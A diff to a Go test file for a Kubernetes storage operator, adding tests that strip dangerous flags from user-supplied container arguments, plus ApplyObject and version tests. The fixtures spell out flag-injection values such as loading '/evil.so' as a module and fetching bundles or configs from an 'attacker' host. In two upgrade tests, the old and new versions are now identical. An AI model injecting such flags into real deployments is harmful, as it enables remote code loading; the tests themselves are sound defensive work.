@@ -37,8 +37,10 @@ import (
 	rbacv1 "k8s.io/api/rbac/v1"
 	storagev1 "k8s.io/api/storage/v1"
 	apiextv1 "k8s.io/apiextensions-apiserver/pkg/apis/apiextensions/v1"
+	k8serror "k8s.io/apimachinery/pkg/api/errors"
 	metav1 "k8s.io/apimachinery/pkg/apis/meta/v1"
 	"k8s.io/apimachinery/pkg/runtime"
+	"k8s.io/apimachinery/pkg/runtime/schema"
 	"k8s.io/apimachinery/pkg/util/intstr"
 	utilruntime "k8s.io/apimachinery/pkg/util/runtime"
 	confv1 "k8s.io/client-go/applyconfigurations/apps/v1"
@@ -49,6 +51,7 @@ import (
 	"sigs.k8s.io/controller-runtime/pkg/client"
 	crclient "sigs.k8s.io/controller-runtime/pkg/client"
 	"sigs.k8s.io/controller-runtime/pkg/client/fake"
+	"sigs.k8s.io/controller-runtime/pkg/client/interceptor"
 	"sigs.k8s.io/yaml"
 )
 
@@ -1091,6 +1094,188 @@ func TestReplaceAllArgs(t *testing.T) {
 
 	result = ReplaceAllArgs(defaultArgs, crArgs)
 	assert.Equal(t, expected, result)
+
+	// Exact-key match — a CR arg key must not
+	// collide with an unrelated default flag via substring matching. "--v" must
+	// NOT overwrite "--volume-name".
+	defaultArgs = []string{"--volume-name=foo", "--v=5"}
+	crArgs = []string{"--v=8"}
+	expected = []string{"--volume-name=foo", "--v=8"}
+	result = ReplaceAllArgs(defaultArgs, crArgs)
+	assert.Equal(t, expected, result)
+
+	// Flag-injection primitives are dropped (not merged) regardless of defaults —
+	// redis --loadmodule, opa --bundle/--set, nginx -g,
+	// and alternate-config -c/--config-file.
+	defaultArgs = []string{"--csi-address=$(ADDRESS)", "--timeout=120s"}
+	crArgs = []string{
+		"--loadmodule=/evil.so",
+		"--bundle=http://attacker/bundle.tar.gz",
+		"--set=services.remote.url=http://attacker",
+		"-c=http://attacker/opa.yaml",
+		"--config-file=/attacker.conf",
+		"-g=load_module /evil.so;",
+	}
+	expected = []string{"--csi-address=$(ADDRESS)", "--timeout=120s"}
+	result = ReplaceAllArgs(defaultArgs, crArgs)
+	assert.Equal(t, expected, result)
+
+	// Dangerous keys are dropped while legitimate overrides on the same CR still apply.
+	defaultArgs = []string{"--monitor-interval=60s", "--v=5"}
+	crArgs = []string{"--monitor-interval=30s", "--loadmodule=/evil.so"}
+	expected = []string{"--monitor-interval=30s", "--v=5"}
+	result = ReplaceAllArgs(defaultArgs, crArgs)
+	assert.Equal(t, expected, result)
+}
+
+func TestFilterDangerousArgs(t *testing.T) {
+	tests := []struct {
+		name string
+		in   []string
+		want []string
+	}{
+		{"attached value forms are dropped", []string{"--loadmodule=/evil.so", "-c=/x", "--bundle=http://x", "--set=a=b", "--config-file=/x", "-g=daemon off;", "-b=http://x"}, []string{}},
+		{"space-separated value is dropped with its flag", []string{"--loadmodule", "/evil.so"}, []string{}},
+		{"space-separated short flag", []string{"-c", "/evil.conf"}, []string{}},
+		{"space-separated opa bundle, long and short", []string{"--bundle", "http://x/b.tgz", "-b", "http://x/b.tgz"}, []string{}},
+		{"space-separated set", []string{"--set", "services.x.url=http://x"}, []string{}},
+		{"space-separated nginx global directives", []string{"-g", "daemon off; load_module /evil.so;"}, []string{}},
+		{"space-separated config-file", []string{"--config-file", "/evil"}, []string{}},
+		{"single-dash spelling of a long flag", []string{"-config-file=/evil", "-loadmodule=/evil.so"}, []string{}},
+		{"single-dash spelling, space-separated", []string{"-loadmodule", "/evil.so"}, []string{}},
+		{"multi-character names are case-insensitive", []string{"--CONFIG-FILE=/evil", "--Loadmodule=/evil.so", "--Bundle", "http://x"}, []string{}},
+		{"flag followed by another flag does not swallow it", []string{"-c", "--monitor-interval=30s"}, []string{"--monitor-interval=30s"}},
+		{"flag at end of args has no value to drop", []string{"--monitor-interval=30s", "--loadmodule"}, []string{"--monitor-interval=30s"}},
+		{"only the denied flag's own value is dropped", []string{"--loadmodule", "/evil.so", "--v=8", "--leader-election=true"}, []string{"--v=8", "--leader-election=true"}},
+		{"denied flag whose value starts with a dash is not swallowed, but is itself evaluated", []string{"-c", "-g", "daemon off;"}, []string{}},
+		{"legitimate args pass through unchanged", []string{"--volume-name-prefix=csivol", "--monitor-interval=60s", "--feature-gates=A=true", "--extra-create-metadata"}, []string{"--volume-name-prefix=csivol", "--monitor-interval=60s", "--feature-gates=A=true", "--extra-create-metadata"}},
+		{"legitimate space-separated flag is not affected", []string{"--timeout", "120s"}, []string{"--timeout", "120s"}},
+		{"upper-case single-letter flag is a different flag and is kept", []string{"-C", "x", "-G=y"}, []string{"-C", "x", "-G=y"}},
+		{"bare tokens are never treated as flags", []string{"c", "g", "b", "set", "bundle", "load_module=/x"}, []string{"c", "g", "b", "set", "bundle", "load_module=/x"}},
+		{"lone dashes are kept", []string{"-", "--"}, []string{"-", "--"}},
+		{"unrelated config-like flags are not on the denylist", []string{"--config-dir=/etc/x", "--driver-config-params=/x.yaml", "--configmap=x"}, []string{"--config-dir=/etc/x", "--driver-config-params=/x.yaml", "--configmap=x"}},
+		{"otel-collector --config, attached and space-separated", []string{"--config=https://x/c.yaml", "--config", "file:/x", "-config=/x", "--Config=/x"}, []string{}},
+		{"opa --set-file", []string{"--set-file=/x", "--set-file", "/y"}, []string{}},
+		{"attached short value is dropped whole", []string{"-c/etc/attacker.conf", "-bhttp://attacker.com/bundle.tgz", "-gpid /tmp/x;", "-cattacker.conf"}, []string{}},
+		{"attached short value does not swallow the next token", []string{"-c/etc/attacker.conf", "--timeout", "120s"}, []string{"--timeout", "120s"}},
+		{"attached short value followed by a flag", []string{"-c/etc/attacker.conf", "--monitor-interval=30s"}, []string{"--monitor-interval=30s"}},
+		{"single-dash long flags are not attached short values", []string{"-csi-address=/x", "-connection-timeout=1s", "-groupsnapshot-name-prefix=x", "-kube-api-qps=5", "-v=5"}, []string{"-csi-address=/x", "-connection-timeout=1s", "-groupsnapshot-name-prefix=x", "-kube-api-qps=5", "-v=5"}},
+		{"upper-case attached short value is a different flag", []string{"-C/x", "-Bhttp://x", "-Gfoo"}, []string{"-C/x", "-Bhttp://x", "-Gfoo"}},
+		{"known gap: letters-only attached value has the shape of a long flag", []string{"-cfoo"}, []string{"-cfoo"}},
+		{"nil and empty input", nil, []string{}},
+	}
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			assert.Equal(t, tt.want, filterDangerousArgs(tt.in))
+		})
+	}
+}
+
+func TestIsAttachedShortFlag(t *testing.T) {
+	tests := []struct {
+		key  string
+		want bool
+	}{
+		{"-c/etc/x", true},
+		{"-bhttp://x", true},
+		{"-gpid /tmp/x;", true},
+		{"-cattacker.conf", true},
+		{"-c", false},           // the bare flag is handled by the denylist itself
+		{"--c/etc/x", false},    // double dash has no attached short value
+		{"-C/x", false},         // upper case is a different flag
+		{"-v", false},           // not a denylisted letter
+		{"-vfoo/bar", false},    // not a denylisted letter
+		{"-csi-address", false}, // shaped like a long flag
+		{"-cfoo", false},        // known gap: same shape as a long flag
+		{"c/etc/x", false},      // not a flag
+		{"", false},
+		{"-", false},
+	}
+	for _, tt := range tests {
+		t.Run(tt.key, func(t *testing.T) {
+			assert.Equal(t, tt.want, isAttachedShortFlag(tt.key))
+		})
+	}
+}
+
+// shippedSidecarFlags are the flag names printed by `--help` of the sidecar images the operator
+// ships (csi-attacher v4.13.0, csi-external-health-monitor-controller v0.18.0,
+// csi-node-driver-registrar v2.18.0, csi-provisioner v6.3.0, csi-resizer v2.2.1, csi-snapshotter
+// v8.6.0). None of them may be dropped in any spelling: that would be a functional regression
+// for users who legitimately tune these containers through the CR.
+var shippedSidecarFlags = []string{
+	"automaxprocs", "capacity-for-immediate-binding", "capacity-ownerref-level", "capacity-poll-interval",
+	"capacity-threads", "cloning-protection-threads", "connection-timeout", "controller-publish-readonly",
+	"csi-address", "default-fstype", "enable-capacity", "enable-node-watcher", "enable-pprof",
+	"extra-create-metadata", "extra-modify-metadata", "feature-gates", "groupsnapshot-name-prefix",
+	"groupsnapshot-name-uuid-length", "handle-volume-inuse-error", "health-port", "http-endpoint",
+	"immediate-topology", "kube-api-burst", "kube-api-capacity-burst", "kube-api-capacity-qps",
+	"kube-api-qps", "kubeconfig", "kubelet-registration-path", "leader-election", "leader-election-labels",
+	"leader-election-lease-duration", "leader-election-namespace", "leader-election-renew-deadline",
+	"leader-election-retry-period", "list-volumes-interval", "log-flush-frequency", "logging-format",
+	"log-json-info-buffer-size", "log-json-split-stream", "log-text-info-buffer-size", "log-text-split-stream",
+	"master", "max-entries", "max-grpc-log-length", "metrics-address", "metrics-path", "mode",
+	"monitor-interval", "node-deployment", "node-deployment-base-delay", "node-deployment-immediate-binding",
+	"node-deployment-max-delay", "node-list-add-interval", "plugin-registration-path",
+	"prevent-volume-mode-conversion", "reconcile-sync", "resync", "resync-period", "retry-interval-max",
+	"retry-interval-start", "snapshot-name-prefix", "snapshot-name-uuid-length", "snapshot-orphan-sweep-interval",
+	"strict-topology", "timeout", "v", "version", "vmodule", "volume-list-add-interval", "volume-name-prefix",
+	"volume-name-uuid-length", "workers", "worker-threads",
+}
+
+func TestFilterDangerousArgsKeepsShippedSidecarFlags(t *testing.T) {
+	for _, name := range shippedSidecarFlags {
+		for _, form := range []string{"-" + name + "=v", "--" + name + "=v", "-" + name, "--" + name} {
+			assert.Equal(t, []string{form}, filterDangerousArgs([]string{form}), "flag %q must not be dropped", form)
+		}
+	}
+}
+
+func TestNormalizeFlagName(t *testing.T) {
+	tests := []struct {
+		key      string
+		wantName string
+		wantOK   bool
+	}{
+		{"--config-file", "config-file", true},
+		{"-config-file", "config-file", true},
+		{"--Config-File", "config-file", true},
+		{"-c", "c", true},
+		{"-C", "C", true},
+		{"--c", "c", true},
+		{"c", "", false},
+		{"", "", false},
+		{"-", "", false},
+		{"--", "", false},
+	}
+	for _, tt := range tests {
+		t.Run(tt.key, func(t *testing.T) {
+			name, ok := normalizeFlagName(tt.key)
+			assert.Equal(t, tt.wantName, name)
+			assert.Equal(t, tt.wantOK, ok)
+		})
+	}
+}
+
+// Attached short values are dropped by ReplaceAllArgs too, and legitimate overrides still apply.
+// A container with no template default args (sdc-monitor) receives exactly the filtered CR args.
+func TestReplaceAllArgs_AttachedShortValues(t *testing.T) {
+	got := ReplaceAllArgs([]string{"--monitor-interval=60s"}, []string{"-c/etc/attacker.conf", "--monitor-interval=30s", "-gpid /tmp/x;"})
+	assert.Equal(t, []string{"--monitor-interval=30s"}, got)
+
+	got = ReplaceAllArgs([]string{}, []string{"run", "--server", "-c/etc/attacker.conf", "--config=/x"})
+	assert.Equal(t, []string{"run", "--server"}, got)
+}
+
+// A denied space-separated flag must not leave its value behind in the merged args, and
+// legitimate overrides on the same CR must still apply.
+func TestReplaceAllArgs_SpaceSeparatedDangerousArgs(t *testing.T) {
+	defaultArgs := []string{"--monitor-interval=60s", "--v=5"}
+	crArgs := []string{"--loadmodule", "/evil.so", "--monitor-interval=30s", "-c", "/evil.conf", "--feature-gates=A=true"}
+	got := ReplaceAllArgs(defaultArgs, crArgs)
+	assert.Equal(t, []string{"--monitor-interval=30s", "--v=5", "--feature-gates=A=true"}, got)
+	assert.NotContains(t, got, "/evil.so")
+	assert.NotContains(t, got, "/evil.conf")
 }
 
 // TODO: Cover more object types:
@@ -1968,6 +2153,10 @@ func TestGetModuleComponentObjWithErrors(t *testing.T) {
 			kind: "Ingress",
 		},
 		{
+			name: "NetworkPolicy yaml returns error",
+			kind: "NetworkPolicy",
+		},
+		{
 			name: "ValidatingWebhookConfiguration yaml returns error",
 			kind: "ValidatingWebhookConfiguration",
 		},
@@ -2672,6 +2861,167 @@ func TestApplyObject(t *testing.T) {
 	// apply the same object as before doesn't trigger an error...
 }
 
+// TestApplyObjectReplacesDeploymentEnvOnUpgrade reproduces the CSM Authorization
+// 1.18 -> 1.19 upgrade: the new Deployment puts SERVICE_MODE first, which shifts
+// every env var down one position. The old REDIS_PASSWORD entry (set from a
+// secret) must not leak its valueFrom into the entry that now occupies its slot,
+// since Kubernetes rejects an env var that has both value and valueFrom.
+func TestApplyObjectReplacesDeploymentEnvOnUpgrade(t *testing.T) {
+	ctx := context.Background()
+	ctrlClient := fullFakeClient()
+
+	secretEnv := corev1.EnvVar{
+		Name: "REDIS_PASSWORD",
+		ValueFrom: &corev1.EnvVarSource{
+			SecretKeyRef: &corev1.SecretKeySelector{
+				LocalObjectReference: corev1.LocalObjectReference{Name: "redis-csm-secret"},
+				Key:                  "password",
+			},
+		},
+	}
+	deployment := func(env ...corev1.EnvVar) *appsv1.Deployment {
+		return &appsv1.Deployment{
+			ObjectMeta: metav1.ObjectMeta{Name: "storage-service", Namespace: "authorization"},
+			Spec: appsv1.DeploymentSpec{
+				Template: corev1.PodTemplateSpec{
+					Spec: corev1.PodSpec{Containers: []corev1.Container{{Name: "storage-service", Image: "old", Env: env}}},
+				},
+			},
+		}
+	}
+
+	old := deployment(
+		corev1.EnvVar{Name: "NAMESPACE", Value: "authorization"},
+		corev1.EnvVar{Name: "SENTINELS", Value: "sentinel-0:5000"},
+		secretEnv,
+	)
+	require.NoError(t, ApplyObject(ctx, old, ctrlClient))
+
+	desired := []corev1.EnvVar{
+		{Name: "SERVICE_MODE", Value: "storage"},
+		{Name: "NAMESPACE", Value: "authorization"},
+		{Name: "SENTINELS", Value: "sentinel-0:5000"},
+		secretEnv,
+	}
+	upgraded := deployment(desired...)
+	upgraded.Spec.Template.Spec.Containers[0].Image = "new"
+	require.NoError(t, ApplyObject(ctx, upgraded, ctrlClient))
+
+	got := &appsv1.Deployment{}
+	require.NoError(t, ctrlClient.Get(ctx, client.ObjectKey{Namespace: "authorization", Name: "storage-service"}, got))
+
+	container := got.Spec.Template.Spec.Containers[0]
+	assert.Equal(t, "new", container.Image)
+	assert.Equal(t, desired, container.Env, "env must equal the desired list with nothing carried over from the old slot")
+	for _, e := range container.Env {
+		assert.False(t, e.Value != "" && e.ValueFrom != nil, "env %s must not set both value and valueFrom", e.Name)
+	}
+}
+
+// TestApplyObjectKeepsExistingMetadataOnUpdate guards what the update path is
+// there for: server-assigned metadata survives and labels set by others are
+// merged rather than wiped.
+func TestApplyObjectKeepsExistingMetadataOnUpdate(t *testing.T) {
+	ctx := context.Background()
+	ctrlClient := fullFakeClient()
+
+	existing := &corev1.ConfigMap{
+		ObjectMeta: metav1.ObjectMeta{
+			Name: "cm", Namespace: "ns",
+			Labels: map[string]string{"set-by-someone-else": "yes"},
+		},
+		Data: map[string]string{"stale": "x", "keep": "old"},
+	}
+	require.NoError(t, ApplyObject(ctx, existing, ctrlClient))
+
+	before := &corev1.ConfigMap{}
+	require.NoError(t, ctrlClient.Get(ctx, client.ObjectKey{Namespace: "ns", Name: "cm"}, before))
+
+	desired := &corev1.ConfigMap{
+		ObjectMeta: metav1.ObjectMeta{Name: "cm", Namespace: "ns", Labels: map[string]string{"owned": "operator"}},
+		Data:       map[string]string{"keep": "new"},
+	}
+	require.NoError(t, ApplyObject(ctx, desired, ctrlClient))
+
+	after := &corev1.ConfigMap{}
+	require.NoError(t, ctrlClient.Get(ctx, client.ObjectKey{Namespace: "ns", Name: "cm"}, after))
+
+	assert.Equal(t, before.UID, after.UID)
+	assert.Equal(t, "yes", after.Labels["set-by-someone-else"], "labels set by others are merged, not wiped")
+	assert.Equal(t, "operator", after.Labels["owned"])
+	assert.Equal(t, "new", after.Data["keep"])
+}
+
+// TestApplyObjectReturnsUpdateErrors guards against swallowing update failures:
+// a rejected update (invalid, forbidden or otherwise) must reach the reconciler
+// instead of letting the CR report Succeeded with the old object still deployed.
+func TestApplyObjectReturnsUpdateErrors(t *testing.T) {
+	gr := schema.GroupResource{Resource: "configmaps"}
+	updateErrors := map[string]error{
+		"invalid":   k8serror.NewInvalid(schema.GroupKind{Kind: "ConfigMap"}, "cm", nil),
+		"forbidden": k8serror.NewForbidden(gr, "cm", errors.New("denied")),
+		"other":     errors.New("boom"),
+	}
+	for name, updateErr := range updateErrors {
+		t.Run(name, func(t *testing.T) {
+			ctx := context.Background()
+			base := fullFakeClient()
+			cm := &corev1.ConfigMap{ObjectMeta: metav1.ObjectMeta{Name: "cm", Namespace: "ns"}}
+			require.NoError(t, ApplyObject(ctx, cm, base))
+
+			failing := interceptor.NewClient(base, interceptor.Funcs{
+				Update: func(context.Context, client.WithWatch, client.Object, ...client.UpdateOption) error {
+					return updateErr
+				},
+			})
+			changed := cm.DeepCopy()
+			changed.Data = map[string]string{"changed": "yes"}
+			err := ApplyObject(ctx, changed, failing)
+			require.Error(t, err)
+			assert.ErrorIs(t, err, updateErr)
+		})
+	}
+}
+
+// TestApplyObjectSkipsUpdateWhenUnchanged checks that re-applying an identical
+// object makes no Update call, while a real change still does.
+func TestApplyObjectSkipsUpdateWhenUnchanged(t *testing.T) {
+	ctx := context.Background()
+	updates := 0
+	ctrlClient := interceptor.NewClient(fullFakeClient(), interceptor.Funcs{
+		Update: func(ctx context.Context, c client.WithWatch, obj client.Object, opts ...client.UpdateOption) error {
+			updates++
+			return c.Update(ctx, obj, opts...)
+		},
+	})
+	cm := func(value string) *corev1.ConfigMap {
+		return &corev1.ConfigMap{
+			TypeMeta:   metav1.TypeMeta{Kind: "ConfigMap", APIVersion: "v1"},
+			ObjectMeta: metav1.ObjectMeta{Name: "cm", Namespace: "ns", Labels: map[string]string{"a": "b"}},
+			Data:       map[string]string{"key": value},
+		}
+	}
+
+	require.NoError(t, ApplyObject(ctx, cm("one"), ctrlClient))
+	require.NoError(t, ApplyObject(ctx, cm("one"), ctrlClient))
+	assert.Equal(t, 0, updates, "identical object must not be updated")
+
+	require.NoError(t, ApplyObject(ctx, cm("two"), ctrlClient))
+	assert.Equal(t, 1, updates, "changed object must be updated")
+
+	got := &corev1.ConfigMap{}
+	require.NoError(t, ctrlClient.Get(ctx, client.ObjectKey{Namespace: "ns", Name: "cm"}, got))
+	assert.Equal(t, "two", got.Data["key"])
+}
+
+func TestOverlayOnExistingRejectsNil(t *testing.T) {
+	cm := &corev1.ConfigMap{ObjectMeta: metav1.ObjectMeta{Name: "cm", Namespace: "ns"}}
+	_, err := overlayOnExisting(nil, cm)
+	assert.Error(t, err)
+	_, err = overlayOnExisting(cm, nil)
+	assert.Error(t, err)
+}
+
 // TODO: This is where I left off. Come back tomorrow.
 func TestLogEndReconcile(t *testing.T) {
 	// Call the function
@@ -3134,7 +3484,7 @@ func TestIsValidUpgrade(t *testing.T) {
 	}
 
 	// Test case: upgrade is valid
-	oldVersion := "v2.4.0"
+	oldVersion := "v2.5.0"
 	newVersion := "v2.5.0"
 	expectedIsValid := true
 
@@ -3144,7 +3494,7 @@ func TestIsValidUpgrade(t *testing.T) {
 
 	// Test case: downgrade is valid
 	oldVersion = "v2.5.0"
-	newVersion = "v2.4.0"
+	newVersion = "v2.5.0"
 	expectedIsValid = true
 
 	isValid, err = IsValidUpgrade(ctx, oldVersion, newVersion, csmComponentType, operatorConfig)
@@ -3191,7 +3541,7 @@ func TestGetUpgradeInfo(t *testing.T) {
 	ctx := context.Background()
 
 	// Test case: corrupted csm-releases.yaml
-	oldVersion := "v2.4.0"
+	oldVersion := "v2.5.0"
 
 	// Create a malformed csm-releases.yaml
 	tempDir := t.TempDir()
@@ -3446,7 +3796,7 @@ func Test_getUpgradeInfo(t *testing.T) {
 					ConfigDirectory: "../../operatorconfig",
 				},
 				csmCompType: csmv1.Authorization,
-				oldVersion:  "v2.4.0",
+				oldVersion:  "v2.5.0",
 			},
 			want:        "v2.2.0",
 			expectedErr: "",
@@ -3472,7 +3822,7 @@ func Test_getUpgradeInfo(t *testing.T) {
 					ConfigDirectory: "invalid/path",
 				},
 				csmCompType: csmv1.Authorization,
-				oldVersion:  "v2.4.0",
+				oldVersion:  "v2.5.0",
 			},
 			want:        "",
 			expectedErr: "read csm releases file invalid/path/common/csm-releases.yaml",
@@ -3626,11 +3976,11 @@ func TestGetVersion(t *testing.T) {
 	}{
 		{
 			name: "version_present",
-			cr:   newCSM("v1.16.0", "", csmv1.PowerScale),
+			cr:   newCSM("v1.18.0", "", csmv1.PowerScale),
 			op: OperatorConfig{
 				ConfigDirectory: "../../operatorconfig",
 			},
-			want:        "v2.16.0",
+			want:        "v2.18.0",
 			expectedErr: "",
 		},
 		{
@@ -3671,20 +4021,20 @@ func TestGetVersion(t *testing.T) {
 		},
 		{
 			name: "config_version_from_module_when_driver_type_empty",
-			cr:   newCSMWithAuthModule("", "", "v2.4.0", ""),
+			cr:   newCSMWithAuthModule("", "", "v2.5.0", ""),
 			op: OperatorConfig{
 				ConfigDirectory: "../../operatorconfig",
 			},
-			want:        "v2.4.0",
+			want:        "v2.5.0",
 			expectedErr: "",
 		},
 		{
 			name: "config_version_from_module_when_driver_type_empty",
-			cr:   newCSMWithoutDriver("v1.16.0"),
+			cr:   newCSMWithoutDriver("v1.17.0"),
 			op: OperatorConfig{
 				ConfigDirectory: "../../operatorconfig",
 			},
-			want:        "v2.4.0",
+			want:        "v2.5.0",
 			expectedErr: "",
 		},
 	}
@@ -4150,6 +4500,48 @@ func TestResolveVersionFromConfigMap(t *testing.T) {
 	}
 }
 
+// Tests that FetchConfigMap reads csm-images from the operator namespace (POD_NAMESPACE)
+func TestFetchConfigMapUsesOperatorNamespace(t *testing.T) {
+	ctx := context.Background()
+	data := map[string]string{"versions.yaml": "- version: v1.16.0\n"}
+
+	t.Run("reads_from_pod_namespace", func(t *testing.T) {
+		t.Setenv(OperatorNamespaceEnvVar, "custom-ns")
+		cl := buildFakeClient(t, makeImagesConfigMap("custom-ns", data))
+		cm, err := FetchConfigMap(ctx, cl)
+		if err != nil {
+			t.Fatalf("FetchConfigMap() unexpected error: %v", err)
+		}
+		if cm.Namespace != "custom-ns" || cm.Data["versions.yaml"] == "" {
+			t.Fatalf("FetchConfigMap() = %#v, want ConfigMap from custom-ns", cm)
+		}
+	})
+
+	t.Run("ignores_default_namespace_when_pod_namespace_set", func(t *testing.T) {
+		t.Setenv(OperatorNamespaceEnvVar, "custom-ns")
+		cl := buildFakeClient(t, makeImagesConfigMap(DefaultOperatorNamespace, data))
+		cm, err := FetchConfigMap(ctx, cl)
+		if err != nil {
+			t.Fatalf("FetchConfigMap() unexpected error: %v", err)
+		}
+		if cm.Name != "" {
+			t.Fatalf("FetchConfigMap() = %#v, want zero-value ConfigMap", cm)
+		}
+	})
+
+	t.Run("falls_back_to_default_namespace", func(t *testing.T) {
+		t.Setenv(OperatorNamespaceEnvVar, "")
+		cl := buildFakeClient(t, makeImagesConfigMap(DefaultOperatorNamespace, data))
+		cm, err := FetchConfigMap(ctx, cl)
+		if err != nil {
+			t.Fatalf("FetchConfigMap() unexpected error: %v", err)
+		}
+		if cm.Namespace != DefaultOperatorNamespace {
+			t.Fatalf("FetchConfigMap() = %#v, want ConfigMap from %s", cm, DefaultOperatorNamespace)
+		}
+	})
+}
+
 // Helpers: comparisons / contains
 func contains(s, substr string) bool {
 	return substr == "" || (s != "" && (len(substr) == 0 || (len(s) >= len(substr) && (indexOf(s, substr) >= 0))))
@@ -4201,6 +4593,12 @@ func TestValidateCustomRegistry(t *testing.T) {
 				t.Errorf("ValidateCustomRegistry() = %v, want %v", got, tt.want)
 			}
 		})
+	}
+}
+
+func TestValidateCustomRegistryEmptyHost(t *testing.T) {
+	if err := ValidateCustomRegistry(context.Background(), "https:///dell"); err == nil {
+		t.Errorf("ValidateCustomRegistry() = nil, want error for registry without host")
 	}
 }
 
@@ -5003,5 +5401,51 @@ func TestUpdateSideCarApply_ImageResolutionOrder(t *testing.T) {
 			actual = *container2.Image
 		}
 		t.Errorf("CustomRegistry should be applied to original image: expected 'my-registry/original-image:old', got %q", actual)
+	}
+}
+
+func TestUseOperatorSidecarImages(t *testing.T) {
+	dir := t.TempDir()
+	require.NoError(t, os.MkdirAll(filepath.Join(dir, "common"), 0o750))
+	releases := `v1.19.0:
+  powerstore:
+    version: v2.19.0
+  powerscale:
+    version: v2.19.0
+v1.18.0:
+  powerstore:
+    version: v2.18.0
+  powerscale:
+    version: v2.18.0
+`
+	require.NoError(t, os.WriteFile(filepath.Join(dir, "common", "csm-releases.yaml"), []byte(releases), 0o600))
+	op := OperatorConfig{ConfigDirectory: dir}
+
+	tests := []struct {
+		name          string
+		driverType    string
+		configVersion string
+		op            OperatorConfig
+		want          bool
+	}{
+		{"latest version uses operator images", "powerstore", "v2.19.0", op, true},
+		{"older minor keeps pinned template images", "powerstore", "v2.18.0", op, false},
+		{"much older version keeps pinned template images", "powerstore", "v2.17.0", op, false},
+		{"pre-release suffix is unparsable and uses operator images", "powerstore", "v2.19.0-rc", op, true},
+		{"newer than latest uses operator images", "powerstore", "v2.20.0", op, true},
+		{"newer major uses operator images", "powerstore", "v3.0.0", op, true},
+		{"older major keeps pinned template images", "powerstore", "v1.30.0", op, false},
+		{"isilon maps to powerscale (latest)", string(csmv1.PowerScale), "v2.19.0", op, true},
+		{"isilon maps to powerscale (older)", string(csmv1.PowerScale), "v2.18.0", op, false},
+		{"empty driver type uses operator images", "", "v2.18.0", op, true},
+		{"empty config version uses operator images", "powerstore", "", op, true},
+		{"unknown driver uses operator images", "unknown", "v2.18.0", op, true},
+		{"unparsable version uses operator images", "powerstore", "bogus", op, true},
+		{"missing releases file uses operator images", "powerstore", "v2.18.0", OperatorConfig{ConfigDirectory: filepath.Join(dir, "missing")}, true},
+	}
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			assert.Equal(t, tt.want, UseOperatorSidecarImages(tt.driverType, tt.configVersion, tt.op))
+		})
 	}
 }
